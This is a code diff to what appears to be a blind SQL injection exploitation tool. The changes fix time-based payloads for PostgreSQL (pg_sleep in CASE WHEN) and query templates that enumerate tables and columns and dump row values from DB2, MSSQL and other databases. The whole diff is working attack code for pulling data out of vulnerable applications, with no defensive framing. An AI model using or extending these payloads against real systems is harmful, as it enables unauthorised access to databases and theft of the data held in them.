@@ -345,7 +345,10 @@ class BlindExtractor:
             payload = f"{self._prefix} IF ({condition}) {sleep_expr}{self._suffix}"
         elif dbms in ("postgresql", "oracle", "sqlite"):
             # CASE WHEN is standard SQL — works on PG, Oracle, SQLite
-            payload = f"{self._prefix} AND (CASE WHEN ({condition}) THEN {sleep_expr} ELSE 0 END){self._suffix}"
+            if dbms == "postgresql":
+                payload = f"{self._prefix} AND (SELECT CASE WHEN ({condition}) THEN (SELECT 1 FROM pg_sleep({self.time_delay})) ELSE 1 END)=1{self._suffix}"
+            else:
+                payload = f"{self._prefix} AND (CASE WHEN ({condition}) THEN {sleep_expr} ELSE 0 END){self._suffix}"
         else:  # mysql (default)
             payload = f"{self._prefix} AND IF(({condition}),{sleep_expr},0){self._suffix}"
         
@@ -937,7 +940,7 @@ class BlindDumper:
             item_template = (
                 "(SELECT TABNAME FROM SYSCAT.TABLES "
                 "WHERE TABSCHEMA=CURRENT SCHEMA AND TYPE='T' "
-                "ORDER BY TABNAME FETCH FIRST 1 ROWS ONLY OFFSET {offset} ROWS)"
+                "ORDER BY TABNAME OFFSET {offset} ROWS FETCH FIRST 1 ROWS ONLY)"
             )
         else:
             count_expr = (
@@ -1012,7 +1015,7 @@ class BlindDumper:
             item_template = (
                 f"(SELECT TOP 1 column_name FROM (SELECT TOP {{n}} column_name "
                 f"FROM information_schema.columns WHERE table_name='{table}' "
-                f"ORDER BY ordinal_position) AS T ORDER BY column_name DESC)"
+                f"ORDER BY ordinal_position) AS T ORDER BY ordinal_position DESC)"
             )
         elif dbms == "postgresql":
             count_expr = (
@@ -1053,7 +1056,7 @@ class BlindDumper:
             item_template = (
                 f"(SELECT COLNAME FROM SYSCAT.COLUMNS "
                 f"WHERE TABSCHEMA=CURRENT SCHEMA AND TABNAME=UPPER('{table}') "
-                f"ORDER BY COLNO FETCH FIRST 1 ROWS ONLY OFFSET {{offset}} ROWS)"
+                f"ORDER BY COLNO OFFSET {{offset}} ROWS FETCH FIRST 1 ROWS ONLY)"
             )
         else:
             count_expr = (
@@ -1114,7 +1117,7 @@ class BlindDumper:
         elif dbms == "db2":
             return (
                 f"(SELECT CAST({col} AS VARCHAR(512)) FROM {table} "
-                f"FETCH FIRST 1 ROWS ONLY OFFSET {row_idx} ROWS)"
+                f"OFFSET {row_idx} ROWS FETCH FIRST 1 ROWS ONLY)"
             )
         else:
             return f"(SELECT {col} FROM {table} LIMIT {row_idx},1)"
